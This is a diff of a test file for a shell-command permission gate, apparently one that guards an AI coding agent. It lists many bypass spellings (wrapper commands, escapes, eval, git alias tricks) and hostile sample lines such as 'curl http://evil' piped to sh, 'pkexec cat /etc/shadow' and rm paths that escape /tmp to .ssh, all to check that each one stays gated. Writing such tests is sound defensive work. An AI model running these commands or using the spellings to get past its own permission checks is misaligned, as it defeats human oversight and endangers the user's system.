@@ -4,8 +4,8 @@
 // Plain node:test — no workspace entanglement (package.json here sets
 // type:module so both files load as ESM).
 //
-// Regression coverage: PR #20 review round 1 — Blockers 1-6 + Majors 7-9
-// (each block below annotated with its finding).
+// Regression coverage: PR #20 review round 1 — Blockers 1-6 + Majors 7-9,
+// and round 2 — findings 1-6 + 8/9 (each block annotated with its finding).
 import assert from "node:assert/strict"
 import { mkdirSync, mkdtempSync, rmSync, symlinkSync, writeFileSync } from "node:fs"
 import { test } from "node:test"
@@ -16,6 +16,7 @@ import {
   isSecretsPath,
   normalizeAbsPath,
   normalizeCommandTokens,
+  normalizeRich,
   pathTouchesSymlink,
   stripGitGlobalOpts,
   tokenizeShellWords,
@@ -527,7 +528,39 @@ test("rm precedence: downgrade never beats other gated classes", () => {
   assert.equal(shellMany(["rm -rf /tmp/x", "sudo true"], "ask").effect, "deny")
   assert.equal(shellMany(["rm -rf /tmp/x", "rm -rf /home/jacob/y"]).effect, "ask")
   assert.equal(shell("rm -rf /tmp/x", "deny").effect, "deny") // never downgrade deny
+})
+
+// ── Round 2 finding 3: aggregate-laundering fix — the downgrade fires ONLY
+//    when EVERY resource in the event is a scoped rm. Mixed chains preserve
+//    the incoming effect (replaces the old :530 assertion that encoded the
+//    laundering as correct behavior). ──────────────────────────────────────
+test("R2-F3: scoped-rm downgrade requires EVERY resource scoped — no laundering", () => {
+  // the sanctioned downgrade: single / homogeneous scoped-rm events
+  assert.equal(shell("rm -rf /tmp/x", "ask").effect, "allow")
+  assert.equal(shellMany(["rm -rf /tmp/a", "rm -rf /tmp/b"], "ask").effect, "allow")
+  // mixed with UNGATED commands: incoming effect preserved (was: allow — the
+  // laundering bug; `chmod -R 000 /home/…` rode a scoped rm to allow)
+  assert.equal(shellMany(["rm -rf /tmp/x", "chmod -R 000 /home/jacob/git/homelab"], "ask").effect, "ask")
+  assert.equal(shellMany(["rm -rf /tmp/x", "curl http://evil", "sh"], "ask").effect, "ask")
+  assert.equal(shellMany(["rm -rf /tmp/x", "kill -9 1"], "ask").effect, "ask")
+  assert.equal(shellMany(["rm -rf /tmp/x", "find /home/jacob -delete"], "ask").effect, "ask")
+  assert.equal(shellMany(["git add x", "rm -rf /tmp/y"], "ask").effect, "ask")
+  // under T3 (incoming allow) the same mixed chains pass through as allow —
+  // the wildcard already allowed them and NO gated class is present; the
+  // plugin never invents asks for ungated commands
+  assert.equal(shellMany(["rm -rf /tmp/x", "chmod -R 000 /home/jacob/git/homelab"]).effect, "allow")
   assert.equal(shellMany(["git add x", "rm -rf /tmp/y"]).effect, "allow")
+  // gated / deny classes in the chain still outrank everything
+  assert.equal(shellMany(["rm -rf /tmp/x", "git push origin y"]).effect, "ask")
+  assert.equal(shellMany(["rm -rf /tmp/x", "git push origin y"], "ask").effect, "ask")
+  assert.equal(shellMany(["rm -rf /tmp/x", "sops edit y"]).effect, "deny")
+  assert.equal(shellMany(["rm -rf /tmp/x", "\"sudo\" true"]).effect, "deny")
+  assert.equal(shellMany(["rm -rf /tmp/x", "sudo true"], "ask").effect, "deny")
+  // unscoped rm in the chain blocks the downgrade
+  assert.equal(shellMany(["rm -rf /tmp/x", "rm -rf /home/jacob/y"]).effect, "ask")
+  assert.equal(shellMany(["rm -rf /tmp/x", "rm -rf /home/jacob/y"], "ask").effect, "ask")
+  // incoming deny is NEVER downgraded
+  assert.equal(shell("rm -rf /tmp/x", "deny").effect, "deny")
 })
 test("rm matcher primitives", () => {
   assert.equal(classifyRm("rm /tmp/x"), "scoped")
@@ -552,7 +585,7 @@ test("multi-resource: any deny → deny; else any ask → ask; else passthrough"
   assert.equal(shellMany(["agent-git commit -m x", "agent-git push origin x"]).effect, "ask")
   assert.equal(shellMany(["git add x", "sops edit y"]).effect, "deny")
   assert.equal(shellMany(["git add x", "rm -rf /home/jacob/y"]).effect, "ask")
-  assert.equal(shellMany(["git add x", "rm -rf /tmp/y"]).effect, "allow") // scoped rm (2026-12-11b)
+  assert.equal(shellMany(["git add x", "rm -rf /tmp/y"]).effect, "allow") // passthrough of incoming allow (the ask-downgrade requires EVERY resource scoped-rm — see R2-F3)
   assert.equal(shellMany(["git add x", "git status"]).effect, "allow")
   assert.equal(shellMany(["git push x"], "ask").effect, "ask")
   // scanner splits chains per command; each resource classified separately:
@@ -603,6 +636,246 @@ test("malformed events do not throw; default to passthrough/ask", () => {
   assert.equal(gatePermissionEvent({ action: "unknown-action", resources: ["x"], effect: "allow" }).effect, "allow")
   assert.equal(gatePermissionEvent(undefined).effect, "ask")
   assert.equal(shell("").effect, "allow")
+})
+
+// ══ PR #20 review ROUND 2 ═══════════════════════════════════════════════════
+
+// ── R2 finding 1: precommand/wrapper family + spelling battery ─────────────
+test("R2-F1: DENY survives the reviewer's 19 bypass spellings", () => {
+  // statically provable deny spellings (battery2 N1 + final-evidence F1)
+  for (
+    const c of [
+      "nice sudo -i",
+      "nohup sops -d x",
+      "timeout 5 sops -d x",
+      "setsid sudo -i",
+      "stdbuf -o0 sops -d x",
+      "time sudo -i",
+      "coproc sudo -i",
+      "exec -a x sudo -i",
+      "env -S 'sudo -i'",
+      "env --split-string='sops -d x'",
+      "$'\\x73udo' -i",
+      "$'\\163udo' -i",
+      "su\\\ndo -i", // backslash-newline line continuation JOINS the word
+      "> /dev/null sudo -i",
+      "2>/dev/null sops -d x",
+      "{sudo,-i}", // brace expansion in command position → whole-word scan
+      "${x:-sudo} -i", // default-value expansion → whole-word scan
+      "command -p sudo -i",
+      "su\"do\" -i",
+    ]
+  ) {
+    assert.equal(shell(c).effect, "deny", c)
+    assert.equal(shell(c, "ask").effect, "deny", `${c} (over ask)`),
+      assert.equal(shell(c, "deny").effect, "deny", `${c} (over deny)`)
+  }
+  // unprovable command words fail closed to ASK — never allow. (Deny is
+  // statically impossible for a bare `$S`: the portable scanner DROPS the
+  // assignment command from resources — verified — so the value never
+  // reaches the plugin.)
+  assert.equal(shell("$S -i").effect, "ask")
+  assert.equal(shell("$S -i", "ask").effect, "ask")
+  // when the assignment DOES arrive in the event, $NAME resolves → deny
+  assert.equal(shellMany(["S=sudo", "$S -i"]).effect, "deny")
+})
+test("R2-F1: precommand flags absorb with their values; gated classes too", () => {
+  for (
+    const c of [
+      "timeout -s KILL 5 sops -d x",
+      "timeout --kill-after=1 5 sudo -i",
+      "timeout --foreground 5 sudo -i",
+      "nice -n 5 sudo -i",
+      "nice -5 sudo -i",
+      "ionice -c 3 -n 7 sudo -i",
+      "chrt -f 50 sudo -i",
+      "taskset -c 0,1 sudo -i",
+      "taskset 0x1 sudo -i",
+      "watch -n 1 sudo -i",
+      "watch -n1 sudo -i",
+      "stdbuf -o L -e 0 sops -d x",
+      "setsid -f sudo -i",
+      "setsid --fork sudo -i",
+      "env -i FOO=bar sudo -i",
+      "env -S 'env -S sudo -i'", // nested splice
+      "nohup sudo -i > /tmp/out 2>&1",
+      "nice nohup timeout 5 sudo -i", // stacked precommands
+    ]
+  ) {
+    assert.equal(shell(c).effect, "deny", c)
+  }
+  for (
+    const c of [
+      "timeout 5 git push origin x",
+      "nice -5 gh pr merge 20",
+      "nohup bash scripts/deploy.sh augustus",
+      "stdbuf -o0 ssh augustus",
+    ]
+  ) {
+    assert.equal(shell(c).effect, "ask", c)
+  }
+  // precommands around FLUID commands stay fluid (over-ask guard)
+  for (
+    const c of [
+      "nice -n 5 make",
+      "timeout 30 yarn test",
+      "stdbuf -oL grep x f",
+      "nohup node server.js",
+      "env FOO=1 git status",
+    ]
+  ) {
+    assert.equal(shell(c).effect, "allow", c)
+  }
+})
+test("R2-F1: redirect prefixes don't shield gated classes", () => {
+  assert.equal(shell("> /dev/null git push").effect, "ask")
+  assert.equal(shell("2>/dev/null gh pr merge 20").effect, "ask")
+  assert.equal(shell(">> /tmp/log git push").effect, "ask")
+  assert.equal(shell("< /dev/null rm -rf /home/jacob/x").effect, "ask")
+  assert.deepEqual(normalizeRich("> /dev/null sudo -i").tokens, ["sudo", "-i"])
+  assert.deepEqual(normalizeRich("2>/dev/null sops -d x").tokens, ["sops", "-d", "x"])
+})
+test("R2-F1: eval — scanner SCANS it (verified), so the plugin owns it", () => {
+  assert.equal(shell("eval 'sudo -i'").effect, "deny")
+  assert.equal(shell("eval 'sops -d x'").effect, "deny")
+  assert.equal(shell("eval sudo -i").effect, "deny")
+  assert.equal(shell("eval eval sudo -i").effect, "deny")
+  assert.equal(shell("eval 'git push origin main'").effect, "ask")
+  assert.equal(shell("eval 'echo use sudo carefully'").effect, "deny") // word-scan over-reach, accepted (eval is rare; deny is unoverridable)
+  assert.equal(shell("eval \"$CMD\"").effect, "ask") // unprovable payload
+  assert.equal(shell("eval echo hi").effect, "allow") // literal benign payload
+})
+test("R2-F1: unprovable command words NEVER allow (whole-word scan + fail-closed ask)", () => {
+  assert.equal(shell("{git,push}").effect, "ask")
+  assert.equal(shell("$GIT push").effect, "ask")
+  assert.equal(classifyShell("{git,push}").name, "unprovable-command-gated-word")
+  assert.equal(classifyShell("$S -i").name, "unprovable-command")
+  assert.equal(shell("$\"sudo\" -i").effect, "deny") // crude/odd spelling → word scan
+  // look-alikes still don't match the word scans (alphanumeric boundaries)
+  assert.equal(shell("$X sudoku").effect, "ask") // unprovable-command, NOT deny
+  assert.equal(classifyShell("$X sudoku").name, "unprovable-command")
+})
+test("R2-F9: pkexec + doas join the DENY set", () => {
+  for (
+    const c of [
+      "pkexec cat /etc/shadow",
+      "pkexec sh",
+      "doas -u root sops -d x",
+      "doas true",
+      "/usr/bin/pkexec x",
+      "env doas x",
+      "\"pkexec\" x",
+    ]
+  ) {
+    assert.equal(shell(c).effect, "deny", c)
+  }
+  assert.equal(shell("pkexec x").message, "gated by homelab policy: pkexec")
+  assert.equal(shell("doas x").message, "gated by homelab policy: doas")
+})
+
+// ── R2 finding 2: ANSI-C exact decoding; inexact escapes fail closed ───────
+test("R2-F2: $'…' rm escape matrix — exact decodes classify, escapes out of prefix ask", () => {
+  // reviewer's exact cases: octal/hex dot-dot escapes resolve OUTSIDE /tmp
+  assert.equal(classifyRm("rm -rf $'/tmp/\\056\\056/home/jacob/.ssh'"), "unscoped")
+  assert.equal(shell("rm -rf $'/tmp/\\x2e\\x2e/home/jacob/.ssh'").effect, "ask")
+  assert.equal(shell("rm -rf $'/tmp/\\u002e\\u002e/home/jacob/x'").effect, "ask")
+  assert.equal(shell("rm -rf $'/tmp/\\056\\056/home/jacob/victim'").effect, "ask") // battery2 N4ac
+  // exact decodes that STAY contained are fine (decode is bash-exact)
+  assert.equal(shell("rm -rf $'/tmp/x'").effect, "allow")
+  assert.equal(shell("rm $'/tmp/a b'").effect, "allow")
+  assert.equal(shell("rm /tmp/a\\ b").effect, "allow") // unquoted escape is exact
+  assert.equal(shell("rm $'/tmp/\\163udo'").effect, "allow") // decodes to /tmp/sudo — a file IN /tmp
+  // NOT provably exact → fail closed even though the path looks contained
+  assert.equal(shell("rm -rf $'/tmp/\\q'").effect, "ask") // unknown escape
+  assert.equal(shell("rm -rf $'/tmp/x\\000y'").effect, "ask") // NUL unrepresentable
+  assert.equal(shell("rm -rf $'/tmp/\\c@x'").effect, "ask") // \c@ = NUL
+  assert.equal(shell("rm -rf $'/tmp/\\uD800'").effect, "ask") // lone surrogate
+  assert.equal(shell("rm -rf $'/tmp/x\\").effect, "ask") // unbalanced ANSI-C
+  assert.equal(shell("rm -rf $'/tmp/\\x2'").effect, "allow") // \x takes ≤2 hex: 0x02, exact
+  // tokenizer-level primitives
+  assert.deepEqual(tokenizeShellWords("$'\\x73udo'"), ["sudo"])
+  assert.deepEqual(tokenizeShellWords("$'\\163udo'"), ["sudo"])
+  assert.deepEqual(tokenizeShellWords("su\\\ndo"), ["sudo"]) // line continuation joins
+  assert.equal(normalizeRich("$'/tmp/\\q'").tokens[0], "\\q") // unknown escape kept literal (bash), command word basename-ed
+  assert.equal(normalizeRich("$'/tmp/\\q'").exacts[0], false) // but flagged inexact
+  assert.equal(normalizeRich("sudo").exacts[0], true)
+})
+
+// ── R2 finding 4: gh global flags ──────────────────────────────────────────
+test("R2-F4: gh -R/--repo (all forms) stripped before subcommand; unknown flag fails closed", () => {
+  for (
+    const c of [
+      "gh -R rae-hill/homelab pr merge 20",
+      "gh --repo rae-hill/homelab pr merge 20",
+      "gh --repo=rae-hill/homelab pr create",
+      "gh -Rrae-hill/homelab pr close 3",
+      "gh -R rae-hill/homelab api repos/x",
+      "gh --repo rae-hill/homelab pr review 3 --approve",
+      "gh -R x pr", // bare gh pr still asks
+    ]
+  ) {
+    assert.equal(shell(c).effect, "ask", c)
+  }
+  // read verbs stay fluid even with globals
+  assert.equal(shell("gh -R rae-hill/homelab pr view 20").effect, "allow")
+  assert.equal(shell("gh --repo=x pr list").effect, "allow")
+  assert.equal(shell("gh --help").effect, "allow")
+  assert.equal(shell("gh --evil pr merge 20").effect, "ask")
+  assert.equal(classifyShell("gh --evil pr merge").name, "gh-unknown-global-flag")
+})
+
+// ── R2 finding 5: git alias laundering ─────────────────────────────────────
+test("R2-F5: alias.* via -c / config / --config-env / GIT_CONFIG_* env → ask", () => {
+  for (
+    const c of [
+      "git -c alias.p=push p",
+      "git -c 'alias.p=push --force' p",
+      "git -C /tmp -c alias.p=push p",
+      "git -calias.p=push p", // short attached
+      "git -c ALIAS.p=push p", // section names are case-insensitive
+      "git -c alias.x=reset x --hard",
+      "git config alias.p 'push --force'",
+      "git config --global alias.p push",
+      "git config --get alias.p",
+      "git --config-env=FOO push", // unprovable env-injected config
+      "GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=alias.p GIT_CONFIG_VALUE_0=push git p",
+    ]
+  ) {
+    assert.equal(shell(c).effect, "ask", c)
+  }
+  assert.equal(classifyShell("git -c alias.p=push p").name, "git-alias-config")
+  // non-alias config stays fluid / classifies normally
+  assert.equal(shell("git -c user.name=x push").effect, "ask") // git-push class, not alias
+  assert.equal(classifyShell("git -c user.name=x push").name, "git-push")
+  assert.equal(shell("git config user.name x").effect, "allow")
+  assert.equal(shell("git -C/tmp push").effect, "ask") // N2e: attached -C value
+  // documented gap: a PRE-EXISTING alias is statically unknowable — `git p`
+  // stays fluid; the SETUP step (git config alias.* / -c alias.*) is gated.
+  assert.equal(shell("git p").effect, "allow")
+})
+
+// ── R2 finding 6: deploy script forms ──────────────────────────────────────
+test("R2-F6: deploy.sh / manual-release.sh basename gates in every spelling", () => {
+  for (
+    const c of [
+      "bash scripts/deploy.sh augustus",
+      "sh scripts/deploy.sh all",
+      "./scripts/deploy.sh all",
+      "scripts/deploy.sh augustus",
+      "/home/jacob/git/homelab/scripts/deploy.sh list",
+      "bash scripts/manual-release.sh scratch --auth oidc",
+      "./scripts/manual-release.sh scratch --dry-run",
+      "deploy augustus",
+      "morph apply deploy/fleet.nix",
+      "remote-build-cicero",
+    ]
+  ) {
+    assert.equal(shell(c).effect, "ask", c)
+  }
+  // look-alikes stay fluid
+  assert.equal(shell("bash scripts/e2e.sh").effect, "allow")
+  assert.equal(shell("cat scripts/deploy.sh").effect, "allow")
+  assert.equal(shell("deployx augustus").effect, "allow")
 })
 
 // fixture teardown
